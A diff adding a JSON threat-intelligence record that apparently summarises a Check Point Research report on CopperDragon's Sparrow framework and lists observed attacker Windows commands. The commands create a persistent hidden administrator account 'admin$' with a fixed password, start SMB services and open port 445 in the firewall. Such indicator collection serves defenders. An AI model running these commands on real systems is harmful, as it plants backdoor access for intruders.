@@ -1,0 +1,85 @@
+{
+ "id": "2026-11-10-checkpoint-not-all-that-glitters-is-gold-tracking-copperdragons-sparrow",
+ "source": "checkpoint",
+ "sourceName": "Check Point Research",
+ "title": "Not All That Glitters Is Gold: Tracking CopperDragon’s Sparrow Framework Around the Globe",
+ "url": "https://research.checkpoint.com/2026/not-all-that-glitters-is-gold-tracking-copperdragons-sparrow-framework-around-the-globe/",
+ "published": "2026-11-10",
+ "summary": "Key Points Introduction Over the past year, Check Point Research investigated a series of intrusion campaigns targeting several dozens of high-profile organizations across Latin America, Asia, and Europe. These campaigns initially appeared to be independent operations, each using different backdoors, post-exploitation tools and operational pace. However, we identified numerous connections between the tools and their […]",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /C dir \"<path>\"",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "SquadC backdoor"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net user admin$ \"Admin@123456\" /add /expires:never /passwordchg:no",
+   "program": "net.exe",
+   "section": "Windows Operation"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "wmic useraccount where \"Name='admin$'\" set PasswordExpires=false",
+   "program": "wmic.exe",
+   "section": "Windows Operation"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup administrators admin$ /add",
+   "program": "net.exe",
+   "section": "Windows Operation"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "sc config LanmanServer start= auto",
+   "program": "sc.exe",
+   "section": "Windows Operation"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "sc start LanmanServer",
+   "program": "sc.exe",
+   "section": "Windows Operation"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "sc config LanmanWorkstation start= auto",
+   "program": "sc.exe",
+   "section": "Windows Operation"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "sc start LanmanWorkstation",
+   "program": "sc.exe",
+   "section": "Windows Operation"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "netsh advfirewall firewall delete rule name = \"RasiUwpApp\"",
+   "program": "netsh.exe",
+   "section": "Windows Operation"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "netsh advfirewall firewall add rule name=\"RasiUwpApp\" dir=in action=allow protocol=TCP localport=445 profile=any",
+   "program": "netsh.exe",
+   "section": "Windows Operation"
+  }
+ ]
+}
